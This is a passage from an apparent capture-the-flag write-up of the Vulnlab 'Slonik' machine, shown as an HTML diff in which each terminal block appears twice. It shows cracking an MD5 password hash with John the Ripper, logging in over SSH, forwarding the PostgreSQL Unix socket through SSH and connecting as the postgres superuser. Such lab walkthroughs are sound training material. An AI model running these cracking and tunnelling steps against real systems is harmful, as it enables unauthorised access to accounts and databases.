+<figure class="highlight plaintext is-terminal"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button><div class="highlight-scroll"><pre><span class="is-cmd"><span class="m-prompt">$ </span>j hash --format=Raw-MD5</span>
+Using default input encoding: UTF-8
+Loaded 1 password hash (Raw-MD5 [MD5 256/256 AVX2 8x3])
+Warning: no OpenMP support for this hash type, consider --fork=4
+Press &#x27;q&#x27; or Ctrl-C to abort, almost any other key for status
+&lt;REDACTED&gt;          (?)
+1g 0:00:00:00 DONE (2023-10-29 15:26) 100.0g/s 921600p/s 921600c/s 921600C/s fucklife..sassy123
+Use the &quot;--show --format=Raw-MD5&quot; options to display all of the cracked passwords reliably
+Session completed.</pre></div></figure>
 <p>Alright, at this point, we have our credentials, so perhaps we can SSH in</p>
-<figure class="highlight plaintext is-terminal is-folded" style="--fold-lines:30"><div class="code-bar"><span class="code-lang">Terminal</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line is-cmd"><span class="m-prompt">➜  </span>ssh service@slonik.vl</span><br><span class="line is-out">@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@</span><br><span class="line is-out">@@@@@@@@@@@@@@@@@@/     %@@@@@@@@@@.      @&amp;             @@@@@@@@@@@@@@@@@@@@</span><br><span class="line is-out">@@@@@@@@@@@@@   ############.    ############   ##########*  &amp;@@@@@@@@@@@@@@@</span><br><span class="line is-out">@@@@@@@@@@@  ###############  ###################  /##########  @@@@@@@@@@@@@</span><br><span class="line is-out">@@@@@@@@@@ ###############( #######################(  #########  @@@@@@@@@@@@</span><br><span class="line is-out">@@@@@@@@@  ############### (#########################  ######### @@@@@@@@@@@@</span><br><span class="line is-out">@@@@@@@@@ .##############  ###########################( #######  @@@@@@@@@@@@</span><br><span class="line is-out">@@@@@@@@@  ############## (        ##############        ######  @@@@@@@@@@@@</span><br><span class="line is-out">@@@@@@@@@. ############## #####   # .########### ##  ##  #####. @@@@@@@@@@@@@</span><br><span class="line is-out">@@@@@@@@@@ .############# /########  ########### *##### ###### @@@@@@@@@@@@@@</span><br><span class="line is-out">@@@@@@@@@@. ############# (########( ###########/ ##### ##### (@@@@@@@@@@@@@@</span><br><span class="line is-out">@@@@@@@@@@@  ###########( #########, ############( ####  ### (@@@@@@@@@@@@@@@</span><br><span class="line is-out">@@@@@@@@@@@@ (##########/ #########  ##############  ##  #( @@@@@@@@@@@@@@@@@</span><br><span class="line is-out">@@@@@@@@@@@@( ###########  #######  ################  / #  @@@@@@@@@@@@@@@@@@</span><br><span class="line is-out">@@@@@@@@@@@@@  ############  ####  ###################    @@@@@@@@@@@@@@@@@@@</span><br><span class="line is-out">@@@@@@@@@@@@@@, ##########  @@@      ################            (@@@@@@@@@@@</span><br><span class="line is-out">@@@@@@@@@@@@@@@@ .######  @@@@   ###  ##############  #######   @@@@@@@@@@@@@</span><br><span class="line is-out">@@@@@@@@@@@@@@@@@(  *   @. #######    ############## (@((&amp;@@@@@@@@@@@@@@@@@@@</span><br><span class="line is-out">@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@%&amp;@@@@  #############( @@@@@@@@@@@@@@@@@@@@@@@@</span><br><span class="line is-out">@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@  #############  @@@@@@@@@@@@@@@@@@@@@@@@</span><br><span class="line is-out">@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@/ ############# ,@@@@@@@@@@@@@@@@@@@@@@@@</span><br><span class="line is-out">@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@ ############( @@@@@@@@@@@@@@@@@@@@@@@@@</span><br><span class="line is-out">@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@  ###########  @@@@@@@@@@@@@@@@@@@@@@@@@</span><br><span class="line is-out">@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@  #######*  @@@@@@@@@@@@@@@@@@@@@@@@@@@</span><br><span class="line is-out">@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@&amp;   @@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@</span><br><span class="line is-out">@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@</span><br><span class="line is-out">(service@slonik.vl) Password:</span><br><span class="line is-out">Welcome to Ubuntu 22.04.3 LTS (GNU/Linux 6.2.0-1014-aws x86_64)</span><br><span class="line is-out"></span><br><span class="line is-out"> * Documentation:  https://help.ubuntu.com</span><br><span class="line is-out"> * Management:     https://landscape.canonical.com</span><br><span class="line is-out"> * Support:        https://ubuntu.com/advantage</span><br><span class="line is-out"></span><br><span class="line is-out">  System information as of Tue Oct 31 10:19:02 UTC 2023</span><br><span class="line is-out"></span><br><span class="line is-out">  System load:  0.00927734375     Processes:             124</span><br><span class="line is-out">  Usage of /:   32.3% of 7.57GB   Users logged in:       0</span><br><span class="line is-out">  Memory usage: 23%               IPv4 address for eth0: 10.10.84.117</span><br><span class="line is-out">  Swap usage:   0%</span><br><span class="line is-out"></span><br><span class="line is-out"></span><br><span class="line is-out">Expanded Security Maintenance for Applications is not enabled.</span><br><span class="line is-out"></span><br><span class="line is-out">0 updates can be applied immediately.</span><br><span class="line is-out"></span><br><span class="line is-out">Enable ESM Apps to receive additional future security updates.</span><br><span class="line is-out">See https://ubuntu.com/esm or run: sudo pro status</span><br><span class="line is-out"></span><br><span class="line is-out"></span><br><span class="line is-out">The list of available updates is more than a week old.</span><br><span class="line is-out">To check for new updates run: sudo apt update</span><br><span class="line is-out"></span><br><span class="line is-out">Last login: Tue Oct 24 13:11:33 2023 from 10.10.1.254</span><br><span class="line is-out">Connection to slonik.vl closed.</span><br></pre></td></tr></table></div><div class="code-expand"><button type="button" aria-expanded="false" data-expand-code data-label="Show all 55 lines">Show all 55 lines</button></div></figure>
+<figure class="highlight plaintext is-terminal is-folded" style="--fold-lines:30"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button><div class="highlight-scroll"><pre><span class="is-cmd"><span class="m-prompt">$ </span>ssh service@slonik.vl</span>
+@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@
+@@@@@@@@@@@@@@@@@@/     %@@@@@@@@@@.      @&amp;             @@@@@@@@@@@@@@@@@@@@
+@@@@@@@@@@@@@   ############.    ############   ##########*  &amp;@@@@@@@@@@@@@@@
+@@@@@@@@@@@  ###############  ###################  /##########  @@@@@@@@@@@@@
+@@@@@@@@@@ ###############( #######################(  #########  @@@@@@@@@@@@
+@@@@@@@@@  ############### (#########################  ######### @@@@@@@@@@@@
+@@@@@@@@@ .##############  ###########################( #######  @@@@@@@@@@@@
+@@@@@@@@@  ############## (        ##############        ######  @@@@@@@@@@@@
+@@@@@@@@@. ############## #####   # .########### ##  ##  #####. @@@@@@@@@@@@@
+@@@@@@@@@@ .############# /########  ########### *##### ###### @@@@@@@@@@@@@@
+@@@@@@@@@@. ############# (########( ###########/ ##### ##### (@@@@@@@@@@@@@@
+@@@@@@@@@@@  ###########( #########, ############( ####  ### (@@@@@@@@@@@@@@@
+@@@@@@@@@@@@ (##########/ #########  ##############  ##  #( @@@@@@@@@@@@@@@@@
+@@@@@@@@@@@@( ###########  #######  ################  / #  @@@@@@@@@@@@@@@@@@
+@@@@@@@@@@@@@  ############  ####  ###################    @@@@@@@@@@@@@@@@@@@
+@@@@@@@@@@@@@@, ##########  @@@      ################            (@@@@@@@@@@@
+@@@@@@@@@@@@@@@@ .######  @@@@   ###  ##############  #######   @@@@@@@@@@@@@
+@@@@@@@@@@@@@@@@@(  *   @. #######    ############## (@((&amp;@@@@@@@@@@@@@@@@@@@
+@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@%&amp;@@@@  #############( @@@@@@@@@@@@@@@@@@@@@@@@
+@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@  #############  @@@@@@@@@@@@@@@@@@@@@@@@
+@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@/ ############# ,@@@@@@@@@@@@@@@@@@@@@@@@
+@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@ ############( @@@@@@@@@@@@@@@@@@@@@@@@@
+@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@  ###########  @@@@@@@@@@@@@@@@@@@@@@@@@
+@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@  #######*  @@@@@@@@@@@@@@@@@@@@@@@@@@@
+@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@&amp;   @@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@
+@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@
+(service@slonik.vl) Password:
+Welcome to Ubuntu 22.04.3 LTS (GNU/Linux 6.2.0-1014-aws x86_64)
+
+ * Documentation:  https://help.ubuntu.com
+ * Management:     https://landscape.canonical.com
+ * Support:        https://ubuntu.com/advantage
+
+  System information as of Tue Oct 31 10:19:02 UTC 2023
+
+  System load:  0.00927734375     Processes:             124
+  Usage of /:   32.3% of 7.57GB   Users logged in:       0
+  Memory usage: 23%               IPv4 address for eth0: 10.10.84.117
+  Swap usage:   0%
+
+
+Expanded Security Maintenance for Applications is not enabled.
+
+0 updates can be applied immediately.
+
+Enable ESM Apps to receive additional future security updates.
+See https://ubuntu.com/esm or run: sudo pro status
+
+
+The list of available updates is more than a week old.
+To check for new updates run: sudo apt update
+
+Last login: Tue Oct 24 13:11:33 2023 from 10.10.1.254
+Connection to slonik.vl closed.</pre></div><div class="code-expand"><button type="button" aria-expanded="false" data-expand-code data-label="Show all 55 lines">Show all 55 lines</button></div></figure>
 <p>oops! when we put the password it just closes the SSH connection as you can see</p>
-<figure class="highlight plaintext"><div class="code-bar"><span class="code-lang">Text</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line">Connection to slonik.vl closed.</span><br></pre></td></tr></table></div></figure>
+<figure class="highlight plaintext"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button><div class="highlight-scroll"><pre>Connection to slonik.vl closed.</pre></div></figure>
 <p>Hmmm, weird right? At this point I was so confused then I took a look at the hint in the wiki which says </p>
-<figure class="highlight plaintext"><div class="code-bar"><span class="code-lang">Text</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line">Use ssh forwarding &amp; connect to that socket</span><br></pre></td></tr></table></div></figure>
+<figure class="highlight plaintext"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button><div class="highlight-scroll"><pre>Use ssh forwarding &amp; connect to that socket</pre></div></figure>
 <p>If we take a look at the bash history file, we can see some interesting things. Specifically, this file right here <code>/var/run/postgresql/.s.PGSQL.5432</code> which is a Unix domain socket used by PostgreSQL.</p>
-<figure class="highlight plaintext is-terminal"><div class="code-bar"><span class="code-lang">Terminal</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line is-cmd"><span class="m-prompt">1337@eternal:/home/serioton/vulnlab/slonik/extract/home/service$ </span>cat .bash_history</span><br><span class="line is-out">ls -lah /var/run/postgresql/</span><br><span class="line is-out">file /var/run/postgresql/.s.PGSQL.5432</span><br><span class="line is-out">psql -U postgres</span><br><span class="line is-out">exit</span><br></pre></td></tr></table></div></figure>
+<figure class="highlight plaintext is-terminal"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button><div class="highlight-scroll"><pre><span class="is-cmd"><span class="m-prompt">1337@eternal:/home/serioton/vulnlab/slonik/extract/home/service$ </span>cat .bash_history</span>
+ls -lah /var/run/postgresql/
+file /var/run/postgresql/.s.PGSQL.5432
+psql -U postgres
+exit</pre></div></figure>
 <p>Following the provided hint, we proceed to do a socket forwarding through SSH</p>
-<figure class="highlight plaintext is-terminal"><div class="code-bar"><span class="code-lang">Terminal</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line is-cmd"><span class="m-prompt">➜  </span>ssh -N -L /tmp/.s.PGSQL.5432:/var/run/postgresql/.s.PGSQL.5432 service@slonik.vl</span><br><span class="line is-out">@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@</span><br><span class="line is-out">@@@@@@@@@@@@@@@@@@/     %@@@@@@@@@@.      @&amp;             @@@@@@@@@@@@@@@@@@@@</span><br><span class="line is-out">@@@@@@@@@@@@@   ############.    ############   ##########*  &amp;@@@@@@@@@@@@@@@</span><br><span class="line is-out">@@@@@@@@@@@  ###############  ###################  /##########  @@@@@@@@@@@@@</span><br><span class="line is-out">@@@@@@@@@@ ###############( #######################(  #########  @@@@@@@@@@@@</span><br><span class="line is-out">@@@@@@@@@  ############### (#########################  ######### @@@@@@@@@@@@</span><br><span class="line is-out">@@@@@@@@@ .##############  ###########################( #######  @@@@@@@@@@@@</span><br><span class="line is-out">@@@@@@@@@  ############## (        ##############        ######  @@@@@@@@@@@@</span><br><span class="line is-out">@@@@@@@@@. ############## #####   # .########### ##  ##  #####. @@@@@@@@@@@@@</span><br><span class="line is-out">@@@@@@@@@@ .############# /########  ########### *##### ###### @@@@@@@@@@@@@@</span><br><span class="line is-out">@@@@@@@@@@. ############# (########( ###########/ ##### ##### (@@@@@@@@@@@@@@</span><br><span class="line is-out">@@@@@@@@@@@  ###########( #########, ############( ####  ### (@@@@@@@@@@@@@@@</span><br><span class="line is-out">@@@@@@@@@@@@ (##########/ #########  ##############  ##  #( @@@@@@@@@@@@@@@@@</span><br><span class="line is-out">@@@@@@@@@@@@( ###########  #######  ################  / #  @@@@@@@@@@@@@@@@@@</span><br><span class="line is-out">@@@@@@@@@@@@@  ############  ####  ###################    @@@@@@@@@@@@@@@@@@@</span><br><span class="line is-out">@@@@@@@@@@@@@@, ##########  @@@      ################            (@@@@@@@@@@@</span><br><span class="line is-out">@@@@@@@@@@@@@@@@ .######  @@@@   ###  ##############  #######   @@@@@@@@@@@@@</span><br><span class="line is-out">@@@@@@@@@@@@@@@@@(  *   @. #######    ############## (@((&amp;@@@@@@@@@@@@@@@@@@@</span><br><span class="line is-out">@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@%&amp;@@@@  #############( @@@@@@@@@@@@@@@@@@@@@@@@</span><br><span class="line is-out">@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@  #############  @@@@@@@@@@@@@@@@@@@@@@@@</span><br><span class="line is-out">@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@/ ############# ,@@@@@@@@@@@@@@@@@@@@@@@@</span><br><span class="line is-out">@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@ ############( @@@@@@@@@@@@@@@@@@@@@@@@@</span><br><span class="line is-out">@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@  ###########  @@@@@@@@@@@@@@@@@@@@@@@@@</span><br><span class="line is-out">@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@  #######*  @@@@@@@@@@@@@@@@@@@@@@@@@@@</span><br><span class="line is-out">@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@&amp;   @@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@</span><br><span class="line is-out">@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@</span><br><span class="line is-out">(service@slonik.vl) Password:</span><br></pre></td></tr></table></div></figure>
+<figure class="highlight plaintext is-terminal"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button><div class="highlight-scroll"><pre><span class="is-cmd"><span class="m-prompt">$ </span>ssh -N -L /tmp/.s.PGSQL.5432:/var/run/postgresql/.s.PGSQL.5432 service@slonik.vl</span>
+@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@
+@@@@@@@@@@@@@@@@@@/     %@@@@@@@@@@.      @&amp;             @@@@@@@@@@@@@@@@@@@@
+@@@@@@@@@@@@@   ############.    ############   ##########*  &amp;@@@@@@@@@@@@@@@
+@@@@@@@@@@@  ###############  ###################  /##########  @@@@@@@@@@@@@
+@@@@@@@@@@ ###############( #######################(  #########  @@@@@@@@@@@@
+@@@@@@@@@  ############### (#########################  ######### @@@@@@@@@@@@
+@@@@@@@@@ .##############  ###########################( #######  @@@@@@@@@@@@
+@@@@@@@@@  ############## (        ##############        ######  @@@@@@@@@@@@
+@@@@@@@@@. ############## #####   # .########### ##  ##  #####. @@@@@@@@@@@@@
+@@@@@@@@@@ .############# /########  ########### *##### ###### @@@@@@@@@@@@@@
+@@@@@@@@@@. ############# (########( ###########/ ##### ##### (@@@@@@@@@@@@@@
+@@@@@@@@@@@  ###########( #########, ############( ####  ### (@@@@@@@@@@@@@@@
+@@@@@@@@@@@@ (##########/ #########  ##############  ##  #( @@@@@@@@@@@@@@@@@
+@@@@@@@@@@@@( ###########  #######  ################  / #  @@@@@@@@@@@@@@@@@@
+@@@@@@@@@@@@@  ############  ####  ###################    @@@@@@@@@@@@@@@@@@@
+@@@@@@@@@@@@@@, ##########  @@@      ################            (@@@@@@@@@@@
+@@@@@@@@@@@@@@@@ .######  @@@@   ###  ##############  #######   @@@@@@@@@@@@@
+@@@@@@@@@@@@@@@@@(  *   @. #######    ############## (@((&amp;@@@@@@@@@@@@@@@@@@@
+@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@%&amp;@@@@  #############( @@@@@@@@@@@@@@@@@@@@@@@@
+@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@  #############  @@@@@@@@@@@@@@@@@@@@@@@@
+@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@/ ############# ,@@@@@@@@@@@@@@@@@@@@@@@@
+@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@ ############( @@@@@@@@@@@@@@@@@@@@@@@@@
+@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@  ###########  @@@@@@@@@@@@@@@@@@@@@@@@@
+@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@  #######*  @@@@@@@@@@@@@@@@@@@@@@@@@@@
+@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@&amp;   @@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@
+@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@@
+(service@slonik.vl) Password:</pre></div></figure>
 
 <p>Now, we just need to connect to PostgreSQL locally using the <code class="nb">psql</code> command like this</p>
-<figure class="highlight plaintext is-terminal"><div class="code-bar"><span class="code-lang">Terminal</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line is-cmd"><span class="m-prompt">➜  </span>psql -h /tmp -U postgres</span><br><span class="line is-out"></span><br><span class="line is-out">psql (16.0 (Debian 16.0-2), server 14.9 (Ubuntu 14.9-0ubuntu0.22.04.1))</span><br><span class="line is-out">Type &quot;help&quot; for help.</span><br><span class="line is-out"></span><br><span class="line is-cmd"><span class="m-prompt">postgres=#</span></span><br></pre></td></tr></table></div></figure>
+<figure class="highlight plaintext is-terminal"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button><div class="highlight-scroll"><pre><span class="is-cmd"><span class="m-prompt">$ </span>psql -h /tmp -U postgres</span>
+
+psql (16.0 (Debian 16.0-2), server 14.9 (Ubuntu 14.9-0ubuntu0.22.04.1))
+Type &quot;help&quot; for help.
+
+<span class="is-cmd"><span class="m-prompt">postgres=#</span></span></pre></div></figure>
 
 <p>We can list the databases using the <code class="nb">\list</code> command</p>
-<figure class="highlight sql is-terminal"><div class="code-bar"><span class="code-lang">Terminal</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line is-cmd"><span class="m-prompt">postgres=# </span><span class="operator"></span>\list</span><br><span class="line is-out">                                                   List <span class="keyword">of</span> databases</span><br><span class="line is-out">   Name    <span class="operator">|</span>  Owner   <span class="operator">|</span> Encoding <span class="operator">|</span> Locale Provider <span class="operator">|</span> <span class="keyword">Collate</span> <span class="operator">|</span>  Ctype  <span class="operator">|</span> ICU Locale <span class="operator">|</span> ICU Rules <span class="operator">|</span>   Access privileges</span><br><span class="line is-out"><span class="comment">-----------+----------+----------+-----------------+---------+---------+------------+-----------+-----------------------</span></span><br><span class="line is-out"> postgres  <span class="operator">|</span> postgres <span class="operator">|</span> UTF8     <span class="operator">|</span> libc            <span class="operator">|</span> C.UTF<span class="number">-8</span> <span class="operator">|</span> C.UTF<span class="number">-8</span> <span class="operator">|</span>            <span class="operator">|</span>           <span class="operator">|</span></span><br><span class="line is-out"> service   <span class="operator">|</span> postgres <span class="operator">|</span> UTF8     <span class="operator">|</span> libc            <span class="operator">|</span> C.UTF<span class="number">-8</span> <span class="operator">|</span> C.UTF<span class="number">-8</span> <span class="operator">|</span>            <span class="operator">|</span>           <span class="operator">|</span></span><br><span class="line is-out"> template0 <span class="operator">|</span> postgres <span class="operator">|</span> UTF8     <span class="operator">|</span> libc            <span class="operator">|</span> C.UTF<span class="number">-8</span> <span class="operator">|</span> C.UTF<span class="number">-8</span> <span class="operator">|</span>            <span class="operator">|</span>           <span class="operator">|</span> <span class="operator">=</span>c<span class="operator">/</span>postgres          <span class="operator">+</span></span><br><span class="line is-out">           <span class="operator">|</span>          <span class="operator">|</span>          <span class="operator">|</span>                 <span class="operator">|</span>         <span class="operator">|</span>         <span class="operator">|</span>            <span class="operator">|</span>           <span class="operator">|</span> postgres<span class="operator">=</span>CTc<span class="operator">/</span>postgres</span><br><span class="line is-out"> template1 <span class="operator">|</span> postgres <span class="operator">|</span> UTF8     <span class="operator">|</span> libc            <span class="operator">|</span> C.UTF<span class="number">-8</span> <span class="operator">|</span> C.UTF<span class="number">-8</span> <span class="operator">|</span>            <span class="operator">|</span>           <span class="operator">|</span> <span class="operator">=</span>c<span class="operator">/</span>postgres          <span class="operator">+</span></span><br><span class="line is-out">           <span class="operator">|</span>          <span class="operator">|</span>          <span class="operator">|</span>                 <span class="operator">|</span>         <span class="operator">|</span>         <span class="operator">|</span>            <span class="operator">|</span>           <span class="operator">|</span> postgres<span class="operator">=</span>CTc<span class="operator">/</span>postgres</span><br><span class="line is-out">(<span class="number">4</span> <span class="keyword">rows</span>)</span><br></pre></td></tr></table></div></figure>
+<figure class="highlight sql is-terminal"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button><div class="highlight-scroll"><pre><span class="is-cmd"><span class="m-prompt">postgres=# </span>\list</span>
+                                                   List of databases
+   Name    |  Owner   | Encoding | Locale Provider | Collate |  Ctype  | ICU Locale | ICU Rules |   Access privileges
+-----------+----------+----------+-----------------+---------+---------+------------+-----------+-----------------------
+ postgres  | postgres | UTF8     | libc            | C.UTF-8 | C.UTF-8 |            |           |
+ service   | postgres | UTF8     | libc            | C.UTF-8 | C.UTF-8 |            |           |
+ template0 | postgres | UTF8     | libc            | C.UTF-8 | C.UTF-8 |            |           | =c/postgres          +
+           |          |          |                 |         |         |            |           | postgres=CTc/postgres
+ template1 | postgres | UTF8     | libc            | C.UTF-8 | C.UTF-8 |            |           | =c/postgres          +
+           |          |          |                 |         |         |            |           | postgres=CTc/postgres
+(4 rows)</pre></div></figure>
 <p>Let’s connect to the <em>service</em> database</p>
